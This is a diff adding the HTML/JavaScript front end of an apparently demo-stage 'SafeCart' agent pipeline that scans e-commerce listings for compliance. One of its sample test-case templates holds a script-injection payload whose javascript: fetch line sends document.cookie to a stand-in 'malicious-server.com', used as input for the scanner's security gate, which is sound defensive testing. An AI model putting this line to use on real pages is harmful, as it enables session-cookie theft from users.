@@ -1,0 +1,763 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SafeCart Compliance Dashboard</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-dark: #0a0e17;
+            --card-bg: rgba(18, 26, 47, 0.6);
+            --border-color: rgba(255, 255, 255, 0.08);
+            --text-primary: #f3f4f6;
+            --text-secondary: #9ca3af;
+            --primary: #6366f1;
+            --primary-hover: #4f46e5;
+            --success: #10b981;
+            --success-glow: rgba(16, 185, 129, 0.2);
+            --danger: #ef4444;
+            --danger-glow: rgba(239, 68, 68, 0.2);
+            --warning: #f59e0b;
+            --warning-glow: rgba(245, 158, 11, 0.2);
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Outfit', sans-serif;
+            background-color: var(--bg-dark);
+            color: var(--text-primary);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow-x: hidden;
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(99, 102, 241, 0.05) 0%, transparent 40%),
+                radial-gradient(circle at 90% 80%, rgba(16, 185, 129, 0.05) 0%, transparent 40%);
+        }
+
+        header {
+            padding: 1.5rem 2rem;
+            border-bottom: 1px solid var(--border-color);
+            background: rgba(10, 14, 23, 0.8);
+            backdrop-filter: blur(12px);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo-container {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+        }
+
+        .logo-icon {
+            width: 2.2rem;
+            height: 2.2rem;
+            background: linear-gradient(135deg, var(--primary), var(--success));
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 800;
+            font-size: 1.2rem;
+            color: #ffffff;
+            box-shadow: 0 0 15px rgba(99, 102, 241, 0.4);
+        }
+
+        .logo-text {
+            font-size: 1.4rem;
+            font-weight: 700;
+            background: linear-gradient(135deg, #ffffff, var(--text-secondary));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .header-badge {
+            font-size: 0.75rem;
+            padding: 0.25rem 0.75rem;
+            border-radius: 20px;
+            background: rgba(99, 102, 241, 0.15);
+            color: var(--primary);
+            border: 1px solid rgba(99, 102, 241, 0.3);
+            font-weight: 600;
+            letter-spacing: 0.5px;
+        }
+
+        .main-container {
+            flex: 1;
+            max-width: 1400px;
+            width: 100%;
+            margin: 0 auto;
+            padding: 2rem;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 2rem;
+        }
+
+        @media (max-width: 1024px) {
+            .main-container {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .card {
+            background: var(--card-bg);
+            border: 1px solid var(--border-color);
+            border-radius: 16px;
+            padding: 2rem;
+            backdrop-filter: blur(16px);
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            display: flex;
+            flex-direction: column;
+            gap: 1.5rem;
+        }
+
+        .card-title {
+            font-size: 1.25rem;
+            font-weight: 600;
+            border-bottom: 1px solid var(--border-color);
+            padding-bottom: 0.75rem;
+            margin-bottom: 0.5rem;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        /* Form styling */
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 0.5rem;
+        }
+
+        label {
+            font-size: 0.875rem;
+            font-weight: 500;
+            color: var(--text-secondary);
+        }
+
+        input[type="text"], textarea, select {
+            width: 100%;
+            padding: 0.85rem 1rem;
+            background: rgba(10, 14, 23, 0.6);
+            border: 1px solid var(--border-color);
+            border-radius: 10px;
+            color: var(--text-primary);
+            font-family: inherit;
+            font-size: 0.95rem;
+            transition: all 0.2s ease;
+        }
+
+        input[type="text"]:focus, textarea:focus, select:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 10px rgba(99, 102, 241, 0.2);
+        }
+
+        .input-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 1rem;
+        }
+
+        .test-cases-selector {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 0.5rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .test-case-btn {
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid var(--border-color);
+            padding: 0.4rem 0.8rem;
+            border-radius: 6px;
+            color: var(--text-secondary);
+            font-size: 0.8rem;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .test-case-btn:hover {
+            background: rgba(255, 255, 255, 0.08);
+            color: var(--text-primary);
+        }
+
+        .submit-btn {
+            background: linear-gradient(135deg, var(--primary), #4f46e5);
+            color: #ffffff;
+            border: none;
+            padding: 1rem;
+            border-radius: 10px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 0.5rem;
+            box-shadow: 0 4px 15px rgba(99, 102, 241, 0.3);
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(99, 102, 241, 0.4);
+        }
+
+        .submit-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        /* Results dashboard */
+        .status-badge-container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 2rem 0;
+            border-radius: 12px;
+            background: rgba(255, 255, 255, 0.01);
+            border: 1px dashed var(--border-color);
+        }
+
+        .status-badge {
+            font-size: 1.75rem;
+            font-weight: 800;
+            padding: 0.75rem 2rem;
+            border-radius: 50px;
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            transition: all 0.3s ease;
+        }
+
+        .status-badge.approved {
+            background: var(--success-glow);
+            color: var(--success);
+            border: 1px solid rgba(16, 185, 129, 0.4);
+            box-shadow: 0 0 25px rgba(16, 185, 129, 0.25);
+            animation: pulse-green 2s infinite;
+        }
+
+        .status-badge.rejected {
+            background: var(--danger-glow);
+            color: var(--danger);
+            border: 1px solid rgba(239, 68, 68, 0.4);
+            box-shadow: 0 0 25px rgba(239, 68, 68, 0.25);
+            animation: pulse-red 2s infinite;
+        }
+
+        .status-badge.pending {
+            background: var(--warning-glow);
+            color: var(--warning);
+            border: 1px solid rgba(245, 158, 11, 0.4);
+            box-shadow: 0 0 25px rgba(245, 158, 11, 0.25);
+        }
+
+        .status-badge.idle {
+            background: rgba(255, 255, 255, 0.03);
+            color: var(--text-secondary);
+            border: 1px solid var(--border-color);
+        }
+
+        @keyframes pulse-green {
+            0% { box-shadow: 0 0 0 0 rgba(16, 185, 129, 0.4); }
+            70% { box-shadow: 0 0 0 15px rgba(16, 185, 129, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(16, 185, 129, 0); }
+        }
+
+        @keyframes pulse-red {
+            0% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0.4); }
+            70% { box-shadow: 0 0 0 15px rgba(239, 68, 68, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0); }
+        }
+
+        .results-section {
+            display: flex;
+            flex-direction: column;
+            gap: 1.25rem;
+        }
+
+        .violation-card {
+            background: rgba(239, 68, 68, 0.05);
+            border: 1px solid rgba(239, 68, 68, 0.2);
+            border-radius: 10px;
+            padding: 1.25rem;
+        }
+
+        .violation-title {
+            color: var(--danger);
+            font-weight: 600;
+            font-size: 0.95rem;
+            margin-bottom: 0.5rem;
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+        }
+
+        .violation-list {
+            list-style: none;
+            padding-left: 0.5rem;
+        }
+
+        .violation-list li {
+            font-size: 0.85rem;
+            color: var(--text-primary);
+            position: relative;
+            padding-left: 1.25rem;
+            margin-top: 0.4rem;
+        }
+
+        .violation-list li::before {
+            content: "•";
+            color: var(--danger);
+            font-weight: bold;
+            font-size: 1.2rem;
+            position: absolute;
+            left: 0;
+            top: -3px;
+        }
+
+        /* Accordion for agent detailed reports */
+        .report-accordion {
+            display: flex;
+            flex-direction: column;
+            gap: 0.75rem;
+        }
+
+        .accordion-item {
+            border: 1px solid var(--border-color);
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.01);
+            overflow: hidden;
+        }
+
+        .accordion-header {
+            padding: 1rem 1.25rem;
+            font-size: 0.9rem;
+            font-weight: 600;
+            background: rgba(255, 255, 255, 0.02);
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            user-select: none;
+            transition: background 0.2s ease;
+        }
+
+        .accordion-header:hover {
+            background: rgba(255, 255, 255, 0.04);
+        }
+
+        .accordion-content {
+            padding: 1.25rem;
+            font-size: 0.85rem;
+            line-height: 1.5;
+            color: var(--text-secondary);
+            border-top: 1px solid var(--border-color);
+            background: rgba(10, 14, 23, 0.4);
+            white-space: pre-wrap;
+        }
+
+        .badge {
+            font-size: 0.7rem;
+            padding: 0.2rem 0.5rem;
+            border-radius: 4px;
+            font-weight: 600;
+        }
+
+        .badge.pg {
+            background: rgba(99, 102, 241, 0.15);
+            color: var(--primary);
+            border: 1px solid rgba(99, 102, 241, 0.3);
+        }
+
+        .badge.cb {
+            background: rgba(16, 185, 129, 0.15);
+            color: var(--success);
+            border: 1px solid rgba(16, 185, 129, 0.3);
+        }
+
+        .badge.sc {
+            background: rgba(245, 158, 11, 0.15);
+            color: var(--warning);
+            border: 1px solid rgba(245, 158, 11, 0.3);
+        }
+
+        .spinner {
+            width: 1.2rem;
+            height: 1.2rem;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: #ffffff;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        footer {
+            padding: 1.5rem;
+            text-align: center;
+            font-size: 0.8rem;
+            color: var(--text-secondary);
+            border-top: 1px solid var(--border-color);
+            margin-top: auto;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="logo-container">
+            <div class="logo-icon">SC</div>
+            <div class="logo-text">SafeCart Compliance Copilot</div>
+        </div>
+        <div class="header-badge">Agents for Business Track</div>
+    </header>
+
+    <div class="main-container">
+        <!-- Input Listing Card -->
+        <div class="card">
+            <div class="card-title">
+                <span>E-Commerce Listing Analyzer</span>
+            </div>
+
+            <div class="form-group">
+                <label>Select Demo Test Case Template</label>
+                <div class="test-cases-selector">
+                    <button type="button" class="test-case-btn" onclick="loadTemplate('clean')">Clean Listing</button>
+                    <button type="button" class="test-case-btn" onclick="loadTemplate('credentials')">Exposed Credentials</button>
+                    <button type="button" class="test-case-btn" onclick="loadTemplate('injection')">Script Injection</button>
+                    <button type="button" class="test-case-btn" onclick="loadTemplate('weapon')">Dangerous Goods</button>
+                    <button type="button" class="test-case-btn" onclick="loadTemplate('export')">Export Restriction</button>
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label for="product-title">Product Title</label>
+                <input type="text" id="product-title" placeholder="e.g. Vintage Leather Jacket">
+            </div>
+
+            <div class="input-row">
+                <div class="form-group">
+                    <label for="declared-value">Declared Value ($)</label>
+                    <input type="text" id="declared-value" placeholder="e.g. 150">
+                </div>
+                <div class="form-group">
+                    <label for="category">Product Category</label>
+                    <select id="category">
+                        <option value="apparel">Apparel & Textiles</option>
+                        <option value="electronics">Consumer Electronics</option>
+                        <option value="dangerous_goods">Chemicals & Heavy Materials</option>
+                        <option value="restricted">Tactical & Safety Equipment</option>
+                        <option value="general">General Goods</option>
+                    </select>
+                </div>
+            </div>
+
+            <div class="input-row">
+                <div class="form-group">
+                    <label for="shipping-origin">Shipping Origin</label>
+                    <input type="text" id="shipping-origin" placeholder="e.g. United States">
+                </div>
+                <div class="form-group">
+                    <label for="shipping-destination">Shipping Destination</label>
+                    <input type="text" id="shipping-destination" placeholder="e.g. Germany">
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label for="description">Detailed Description & Extra Details (PII/API Keys)</label>
+                <textarea id="description" rows="5" placeholder="Enter listing description, notes, or test payloads here..."></textarea>
+            </div>
+
+            <button class="submit-btn" id="run-btn" onclick="runAnalysis()">
+                <span id="btn-text">Initiate Compliance Scan</span>
+            </button>
+        </div>
+
+        <!-- Compliance Dashboard Output Card -->
+        <div class="card" style="gap: 2rem;">
+            <div class="card-title">
+                <span>Compliance Assessment Results</span>
+            </div>
+
+            <!-- Status Badge -->
+            <div class="status-badge-container">
+                <div class="status-badge idle" id="main-badge">
+                    <span>No Active Scan</span>
+                </div>
+            </div>
+
+            <!-- Dashboard Sections -->
+            <div class="results-section" id="results-area" style="display: none;">
+                <!-- Flagged Violations Card -->
+                <div class="violation-card" id="violation-panel" style="display: none;">
+                    <div class="violation-title">
+                        <span>⚠️ Compliance Flag Triggered</span>
+                    </div>
+                    <ul class="violation-list" id="violation-list">
+                        <!-- Flagged reasons go here -->
+                    </ul>
+                </div>
+
+                <!-- Accordion detailed reports -->
+                <div class="report-accordion">
+                    <!-- Security Checkpoint -->
+                    <div class="accordion-item">
+                        <div class="accordion-header" onclick="toggleAccordion('sc-content')">
+                            <span>1. Security Checkpoint Gate</span>
+                            <span class="badge sc">Active Filter</span>
+                        </div>
+                        <div class="accordion-content" id="sc-content" style="display: none;">
+                            No data.
+                        </div>
+                    </div>
+
+                    <!-- Orchestrator Routing -->
+                    <div class="accordion-item">
+                        <div class="accordion-header" onclick="toggleAccordion('orch-content')">
+                            <span>2. Compliance Orchestration</span>
+                            <span class="badge pg">Routing Decision</span>
+                        </div>
+                        <div class="accordion-content" id="orch-content" style="display: none;">
+                            No data.
+                        </div>
+                    </div>
+
+                    <!-- Policy Guard -->
+                    <div class="accordion-item" id="pg-accordion">
+                        <div class="accordion-header" onclick="toggleAccordion('pg-content')">
+                            <span>3. Safety & Content Policies Audit</span>
+                            <span class="badge pg">PolicyGuardAgent</span>
+                        </div>
+                        <div class="accordion-content" id="pg-content" style="display: none;">
+                            No audit conducted for this route.
+                        </div>
+                    </div>
+
+                    <!-- Cross Border -->
+                    <div class="accordion-item" id="cb-accordion">
+                        <div class="accordion-header" onclick="toggleAccordion('cb-content')">
+                            <span>4. Cross-Border & Customs Audit</span>
+                            <span class="badge cb">CrossBorderComplianceAgent</span>
+                        </div>
+                        <div class="accordion-content" id="cb-content" style="display: none;">
+                            No audit conducted for this route.
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer>
+        SafeCart Enterprise Safety & Compliance Pipeline • Advanced Agentic Coding
+    </footer>
+
+    <script>
+        function toggleAccordion(id) {
+            const el = document.getElementById(id);
+            if (el.style.display === "none" || el.style.display === "") {
+                el.style.display = "block";
+            } else {
+                el.style.display = "none";
+            }
+        }
+
+        const templates = {
+            clean: {
+                title: "Premium Men's Wool Sweater",
+                value: "89.99",
+                category: "apparel",
+                origin: "United States",
+                dest: "United Kingdom",
+                desc: "High quality wool knit sweater. 100% organic cotton. Safe for international shipping."
+            },
+            credentials: {
+                title: "Standard Seller Account Setup",
+                value: "0.0",
+                category: "general",
+                origin: "India",
+                dest: "United States",
+                desc: "Seller listing token setup process. Configuration details: GOOGLE_API_KEY = AIzaSyDUMMYKEY1234567890. Please synchronize listings automatically."
+            },
+            injection: {
+                title: "Smart Thermostat Controller",
+                value: "129.99",
+                category: "electronics",
+                origin: "China",
+                dest: "Canada",
+                desc: "Smart device controller. <script>alert('SQL injection vulnerability test');</script> Access token validator: javascript:fetch('http://malicious-server.com?cookies=' + document.cookie)"
+            },
+            weapon: {
+                title: "Military Grade Survival Axe & Knife set",
+                value: "75.00",
+                category: "restricted",
+                origin: "United States",
+                dest: "Japan",
+                desc: "Double-sided tactical hunting axe with a built-in fire starter and wire cutters. Listing includes specialized combat sheath. Requires customs declaration."
+            },
+            export: {
+                title: "Hydrazine Anhydrous Propellant Mixture",
+                value: "450.00",
+                category: "dangerous_goods",
+                origin: "United States",
+                dest: "Germany",
+                desc: "High density propellant chemical. Export controlled under category ECCN 1C011 for solid/liquid rocket fuel mixtures."
+            }
+        };
+
+        function loadTemplate(key) {
+            const t = templates[key];
+            if (!t) return;
+            document.getElementById("product-title").value = t.title;
+            document.getElementById("declared-value").value = t.value;
+            document.getElementById("category").value = t.category;
+            document.getElementById("shipping-origin").value = t.origin;
+            document.getElementById("shipping-destination").value = t.dest;
+            document.getElementById("description").value = t.desc;
+        }
+
+        async function runAnalysis() {
+            const title = document.getElementById("product-title").value.trim();
+            const value = document.getElementById("declared-value").value.trim();
+            const category = document.getElementById("category").value;
+            const origin = document.getElementById("shipping-origin").value.trim();
+            const dest = document.getElementById("shipping-destination").value.trim();
+            const desc = document.getElementById("description").value.trim();
+
+            if (!title || !desc) {
+                alert("Product Title and Description are required!");
+                return;
+            }
+
+            const btn = document.getElementById("run-btn");
+            const btnText = document.getElementById("btn-text");
+            const mainBadge = document.getElementById("main-badge");
+            const resultsArea = document.getElementById("results-area");
+            const violationPanel = document.getElementById("violation-panel");
+            const violationList = document.getElementById("violation-list");
+
+            // Reset UI states
+            btn.disabled = true;
+            btnText.innerHTML = '<span class="spinner"></span> Scanning Listing...';
+            mainBadge.className = "status-badge pending";
+            mainBadge.innerHTML = "<span>Pending Evaluation...</span>";
+            resultsArea.style.display = "none";
+            violationPanel.style.display = "none";
+            violationList.innerHTML = "";
+
+            // Collapse accordion items
+            document.getElementById("sc-content").style.display = "none";
+            document.getElementById("orch-content").style.display = "none";
+            document.getElementById("pg-content").style.display = "none";
+            document.getElementById("cb-content").style.display = "none";
+
+            // Format prompt
+            const prompt = `Product Title: ${title}\nDeclared Value: $${value}\nCategory: ${category}\nShipping Origin: ${origin}\nShipping Destination: ${dest}\nDescription: ${desc}`;
+            const sessionId = "session_" + Math.random().toString(36).substring(2, 15);
+
+            try {
+                // Trigger the workflow run
+                const response = await fetch("/run", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify({
+                        app_name: "safecart_compliance",
+                        user_id: "default",
+                        session_id: sessionId,
+                        new_message: {
+                            role: "user",
+                            parts: [{ text: prompt }]
+                        }
+                    })
+                });
+
+                if (!response.ok) {
+                    throw new Error("HTTP error " + response.status);
+                }
+
+                const events = await response.json();
+                console.log("Scan events:", events);
+
+                // Fetch final state/events from session to render results
+                const sessionRes = await fetch(`/apps/safecart_compliance/users/default/sessions/${sessionId}`);
+                if (!sessionRes.ok) {
+                    throw new Error("Failed to load session details");
+                }
+                const sessionData = await sessionRes.json();
+                const state = sessionData.state || {};
+                const sessionEvents = sessionData.events || [];
+
+                // Render badge status
+                const isApproved = state.is_approved !== false;
+                if (isApproved) {
+                    mainBadge.className = "status-badge approved";
+                    mainBadge.innerHTML = "<span>Approved</span>";
+                } else {
+                    mainBadge.className = "status-badge rejected";
+                    mainBadge.innerHTML = "<span>Rejected</span>";
+                }
+
+                // Render flagged violations
+                const reasons = state.flagged_reasons || [];
+                if (reasons.length > 0) {
+                    violationPanel.style.display = "block";
+                    reasons.forEach(r => {
+                        const li = document.createElement("li");
+                        li.textContent = r;
+                        violationList.appendChild(li);
+                    });
+                }
+
+                // Populate accordion contents
+                // 1. Security Checkpoint
+                const scEvent = sessionEvents.find(e => e.node_name === "security_checkpoint");
+                document.getElementById("sc-content").textContent = scEvent ? scEvent.output : "No output from security checkpoint.";
+
+                // 2. Orchestration Decision
+                const orchEvent = sessionEvents.find(e => e.node_name === "OrchestratorAgent");
+                document.getElementById("orch-content").textContent = orchEvent ? orchEvent.output : "No orchestration routing decision required (blocked at security gate).";
+
+                // 3. Policy Guard Audit
+                const pgEvent = sessionEvents.find(e => e.node_name === "PolicyGuardAgent");
+                document.getElementById("pg-content").textContent = pgEvent ? pgEvent.output : "No Safety & Content Policies audit conducted for this route.";
+
+                // 4. Cross Border Audit
+                const cbEvent = sessionEvents.find(e => e.node_name === "CrossBorderComplianceAgent");
+                document.getElementById("cb-content").textContent = cbEvent ? cbEvent.output : "No Cross-Border & Customs audit conducted for this route.";
+
+                resultsArea.style.display = "block";
+            } catch (err) {
+                console.error("Scan failed:", err);
+                mainBadge.className = "status-badge rejected";
+                mainBadge.innerHTML = "<span>Scan Failed</span>";
+                alert("Analysis failed to complete. Ensure the ADK server is running.");
+            } finally {
+                btn.disabled = false;
+                btnText.textContent = "Initiate Compliance Scan";
+            }
+        }
+    </script>
+</body>
+</html>
